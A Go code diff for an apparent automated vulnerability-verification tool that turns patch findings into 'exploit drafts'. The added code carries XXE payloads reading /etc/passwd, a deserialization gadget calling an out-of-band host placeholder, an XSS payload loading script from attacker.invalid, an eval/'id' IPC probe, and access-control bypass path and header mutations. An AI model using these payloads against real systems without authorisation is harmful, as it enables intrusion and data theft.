@@ -15,23 +15,25 @@ import (
 
 // ExploitDraft represents a domain-native Stage 2 verification plan (Draft A unpatched/bypass or Draft B regression).
 type ExploitDraft struct {
-	DraftID         string           `json:"draft_id"`
-	DraftKind       string           `json:"draft_kind"` // A_unpatched | B_regression
-	Domain          string           `json:"domain"`     // web_plugin | js_bundle | api_schema | cloud_iac | k8s | android_apk | git_repo
-	VulnClass       string           `json:"vuln_class"`
-	TargetRoute     string           `json:"target_route"`
-	Method          string           `json:"method,omitempty"`
-	Param           string           `json:"param,omitempty"`
-	ParamIn         string           `json:"param_in,omitempty"`
-	Payloads        []string         `json:"payloads,omitempty"`
-	PrereqSteps     []map[string]any `json:"prereq_steps,omitempty"`
-	SuccessCriteria string           `json:"success_criteria,omitempty"`
-	StandaloneCmd   string           `json:"standalone_cmd,omitempty"`
-	Hypothesis      string           `json:"hypothesis"`
-	FindingKind      string           `json:"finding_kind,omitempty"`
-	FilePath         string           `json:"file_path,omitempty"`
-	SymbolName       string           `json:"symbol_name,omitempty"`
-	RecommendedTools []string         `json:"recommended_tools,omitempty"`
+	DraftID          string            `json:"draft_id"`
+	DraftKind        string            `json:"draft_kind"` // A_unpatched | B_regression
+	Domain           string            `json:"domain"`     // web_plugin | js_bundle | api_schema | cloud_iac | k8s | android_apk | git_repo
+	VulnClass        string            `json:"vuln_class"`
+	TargetRoute      string            `json:"target_route"`
+	Method           string            `json:"method,omitempty"`
+	Param            string            `json:"param,omitempty"`
+	ParamIn          string            `json:"param_in,omitempty"`
+	Payloads         []string          `json:"payloads,omitempty"`
+	PathMutations    []string          `json:"path_mutations,omitempty"`
+	HeaderMutations  map[string]string `json:"header_mutations,omitempty"`
+	PrereqSteps      []map[string]any  `json:"prereq_steps,omitempty"`
+	SuccessCriteria  string            `json:"success_criteria,omitempty"`
+	StandaloneCmd    string            `json:"standalone_cmd,omitempty"`
+	Hypothesis       string            `json:"hypothesis"`
+	FindingKind      string            `json:"finding_kind,omitempty"`
+	FilePath         string            `json:"file_path,omitempty"`
+	SymbolName       string            `json:"symbol_name,omitempty"`
+	RecommendedTools []string          `json:"recommended_tools,omitempty"`
 }
 
 func recommendedToolsForDomain(domain, findingKind, vulnClass string) []string {
@@ -111,6 +113,19 @@ func synthesizeDraftPayloads(sinkClass, findingKind string) (method, param, para
 		return "GET", "file", "query", []string{"../../../../etc/passwd", "..%2f..%2f..%2fetc%2fpasswd"}, "root:x:0:0"
 	case "PROTOTYPE_POLLUTION":
 		return "POST", "payload", "json", []string{`{"__proto__":{"artexPolluted":true}}`, `{"constructor":{"prototype":{"artexPolluted":true}}}`}, "artexPolluted"
+	case "DESER_XXE":
+		return "POST", "xml", "body", []string{
+			`<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>`,
+			`{"@type":"java.net.Inet4Address","val":"__OAST_HOST__"}`,
+			"rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==",
+		}, "root:x:0:0"
+	case "EXT_MANIFEST", "EXT_IPC":
+		return "POST", "message", "json", []string{
+			`{"action":"eval","cmd":"id","origin":"https://attacker.invalid"}`,
+			`{"type":"ARTEX_IPC_PROBE","url":"javascript:alert(1)"}`,
+		}, "ARTEX_IPC_PROBE"
+	case "EXT_CSP":
+		return "GET", "q", "query", []string{`"><script src="https://attacker.invalid/p.js"></script>`, `javascript:alert(1)`}, "alert(1)"
 	case "AUTHZ", "NEW_ENDPOINT", "MASS_ASSIGNMENT_OR_PARAM":
 		if findingKind == "weakened_check" {
 			return "GET", "id", "query", []string{"1", "..;/admin", `{"role":"admin","is_admin":true}`}, "admin"
@@ -184,20 +199,26 @@ func buildDraftsFromFindingWithIntel(f db.PatchSemanticFinding, targetBaseURL st
 	var out []ExploitDraft
 	if f.FindingKind == "added_guard" || f.FindingKind == "removed_guard" || f.FindingKind == "weakened_check" {
 		invHint, _ := f.ASTDelta["inversion_hint"].(string)
-		bypassPayloads := append([]string{}, payloads...)
+		var pathMutations []string
 		if strings.HasPrefix(route, "/") {
-			bypassPayloads = append(bypassPayloads, "..;"+route, route+"%2f", route+"/")
+			pathMutations = []string{"..;" + route, route + "%2f", route + "/"}
+		}
+		headerMutations := map[string]string{
+			"X-Original-URL":  route,
+			"X-Forwarded-For": "127.0.0.1",
 		}
 		out = append(out, ExploitDraft{
-			DraftID:     draftIDHash("A", f.DomainKind, route, f.SymbolName, f.FindingKind),
-			DraftKind:   "A_unpatched",
-			Domain:      f.DomainKind,
-			VulnClass:   vcls,
-			TargetRoute: fullTarget,
-			Method:      method,
-			Param:       param,
-			ParamIn:     paramIn,
-			Payloads:    bypassPayloads,
+			DraftID:         draftIDHash("A", f.DomainKind, route, f.SymbolName, f.FindingKind),
+			DraftKind:       "A_unpatched",
+			Domain:          f.DomainKind,
+			VulnClass:       vcls,
+			TargetRoute:     fullTarget,
+			Method:          method,
+			Param:           param,
+			ParamIn:         paramIn,
+			Payloads:        payloads,
+			PathMutations:   pathMutations,
+			HeaderMutations: headerMutations,
 			PrereqSteps: []map[string]any{
 				{"step": 1, "action": "baseline_probe", "method": "GET", "url": fullTarget},
 			},
@@ -239,16 +260,16 @@ func buildDraftsFromFindingWithIntel(f db.PatchSemanticFinding, targetBaseURL st
 			ParamIn:     paramIn,
 			Payloads:    payloads,
 			PrereqSteps: []map[string]any{
-			{"step": 1, "action": "regression_probe", "method": method, "url": fullTarget},
-		},
-		SuccessCriteria:  criteria,
-		StandaloneCmd:    cmd,
-		Hypothesis:       fmt.Sprintf("Draft B (regression on patched/unknown): %s %s (%s)", f.FindingKind, f.SinkClass, f.SymbolName),
-		FindingKind:      f.FindingKind,
-		FilePath:         f.FilePath,
-		SymbolName:       f.SymbolName,
-		RecommendedTools: recommendedToolsForDomain(f.DomainKind, f.FindingKind, vcls),
-	})
+				{"step": 1, "action": "regression_probe", "method": method, "url": fullTarget},
+			},
+			SuccessCriteria:  criteria,
+			StandaloneCmd:    cmd,
+			Hypothesis:       fmt.Sprintf("Draft B (regression on patched/unknown): %s %s (%s)", f.FindingKind, f.SinkClass, f.SymbolName),
+			FindingKind:      f.FindingKind,
+			FilePath:         f.FilePath,
+			SymbolName:       f.SymbolName,
+			RecommendedTools: recommendedToolsForDomain(f.DomainKind, f.FindingKind, vcls),
+		})
 	}
 	return out
 }
@@ -270,9 +291,9 @@ func (t *ToolSet) patchDraftExploits() actool.CoreTool {
 		}),
 		func(ctx context.Context, input json.RawMessage) (actool.Result, error) {
 			var in struct {
-				DiffEventID   int64                   `json:"diff_event_id"`
+				DiffEventID   int64                     `json:"diff_event_id"`
 				Findings      []db.PatchSemanticFinding `json:"findings"`
-				TargetBaseURL string                  `json:"target_base_url"`
+				TargetBaseURL string                    `json:"target_base_url"`
 			}
 			if err := json.Unmarshal(input, &in); err != nil {
 				return toolErrorf("参数解析失败: %v", err), nil
@@ -302,6 +323,7 @@ func (t *ToolSet) patchDraftExploits() actool.CoreTool {
 			}
 			var drafts []ExploitDraft
 			var seedPatterns, seedSinks, seedRoutes []string
+			hostAssetCache := map[string]int64{}
 			for i := range findings {
 				built := buildDraftsFromFindingWithIntel(findings[i], in.TargetBaseURL, tb)
 				for _, d := range built {
@@ -322,6 +344,8 @@ func (t *ToolSet) patchDraftExploits() actool.CoreTool {
 							"param":             d.Param,
 							"param_in":          d.ParamIn,
 							"payloads":          d.Payloads,
+							"path_mutations":    d.PathMutations,
+							"header_mutations":  d.HeaderMutations,
 							"prereq_steps":      d.PrereqSteps,
 							"success_criteria":  d.SuccessCriteria,
 							"file_path":         d.FilePath,
@@ -353,35 +377,52 @@ func (t *ToolSet) patchDraftExploits() actool.CoreTool {
 							"ast_delta":         findings[i].ASTDelta,
 						}
 					}
-					if pg := t.PrimitiveGraph(); pg != nil {
-						var assetID int64
-						if t.as != nil && t.taskID > 0 && d.TargetRoute != "" {
-							dom := extractHostFromRawURL(d.TargetRoute)
-							if ids, aerr := t.as.ResolveHostAssets(t.taskID, []string{dom}, []string{d.TargetRoute}, 1); aerr == nil && len(ids) > 0 {
-								assetID = ids[0]
-							}
-						}
-						t.persistPrimitive(assetID, Primitive{
-							Class:      normalizePrimitiveClass(d.VulnClass),
-							Name:       fmt.Sprintf("Patch Draft Hypothesis (%s/%s): %s", d.DraftKind, d.Domain, d.SymbolName),
-							Confidence: "inferred",
-							SourceNode: t.ownerNode,
-							AssetID:    assetID,
-							Yields: []Capability{
-								{Type: "PATCH_DRAFT", Key: strings.ToUpper(d.VulnClass), Value: d.TargetRoute},
-							},
-							Context: map[string]any{
-								"draft_id":          d.DraftID,
-								"draft_kind":        d.DraftKind,
-								"domain":            d.Domain,
-								"finding_kind":      d.FindingKind,
-								"url":               d.TargetRoute,
-								"host":              extractHostFromRawURL(d.TargetRoute),
-								"recommended_tools": d.RecommendedTools,
-								"source_tool":       "patch_draft_exploits",
-							},
-						}, false)
+				}
+			}
+			// Batch host asset resolution outside the draft generation loop.
+			if t.as != nil && t.taskID > 0 && len(seedRoutes) > 0 {
+				var uniqDoms []string
+				seenDom := map[string]bool{}
+				for _, r := range seedRoutes {
+					dom := extractHostFromRawURL(r)
+					if dom != "" && !seenDom[dom] {
+						seenDom[dom] = true
+						uniqDoms = append(uniqDoms, dom)
 					}
+				}
+				if ids, aerr := t.as.ResolveHostAssets(t.taskID, uniqDoms, seedRoutes, len(uniqDoms)+4); aerr == nil && len(ids) > 0 {
+					for idx, dom := range uniqDoms {
+						if idx < len(ids) {
+							hostAssetCache[dom] = ids[idx]
+						} else {
+							hostAssetCache[dom] = ids[0]
+						}
+					}
+				}
+			}
+			if pg := t.PrimitiveGraph(); pg != nil {
+				for _, d := range drafts {
+					assetID := hostAssetCache[extractHostFromRawURL(d.TargetRoute)]
+					t.persistPrimitive(assetID, Primitive{
+						Class:      normalizePrimitiveClass(d.VulnClass),
+						Name:       fmt.Sprintf("Patch Draft Hypothesis (%s/%s): %s", d.DraftKind, d.Domain, d.SymbolName),
+						Confidence: "inferred",
+						SourceNode: t.ownerNode,
+						AssetID:    assetID,
+						Yields: []Capability{
+							{Type: "PATCH_DRAFT", Key: strings.ToUpper(d.VulnClass), Value: d.TargetRoute},
+						},
+						Context: map[string]any{
+							"draft_id":          d.DraftID,
+							"draft_kind":        d.DraftKind,
+							"domain":            d.Domain,
+							"finding_kind":      d.FindingKind,
+							"url":               d.TargetRoute,
+							"host":              extractHostFromRawURL(d.TargetRoute),
+							"recommended_tools": d.RecommendedTools,
+							"source_tool":       "patch_draft_exploits",
+						},
+					}, false)
 				}
 			}
 			if store != nil && in.DiffEventID > 0 {
@@ -406,14 +447,14 @@ func (t *ToolSet) patchDraftExploits() actool.CoreTool {
 			}
 
 			return jsonResult(map[string]any{
-				"status":                    "drafted",
-				"diff_event_id":             in.DiffEventID,
-				"exploitation_mode":         t.EffectiveExploitationMode(),
-				"draft_count":               len(drafts),
-				"drafts":                    drafts,
-				"forwarded_to_fuzzers":      forwarded,
-				"forwarded_cloud_surfaces":  forwardedCloud,
-				"forwarded_mobile_targets":  forwardedMobile,
+				"status":                   "drafted",
+				"diff_event_id":            in.DiffEventID,
+				"exploitation_mode":        t.EffectiveExploitationMode(),
+				"draft_count":              len(drafts),
+				"drafts":                   drafts,
+				"forwarded_to_fuzzers":     forwarded,
+				"forwarded_cloud_surfaces": forwardedCloud,
+				"forwarded_mobile_targets": forwardedMobile,
 			})
 		},
 	)
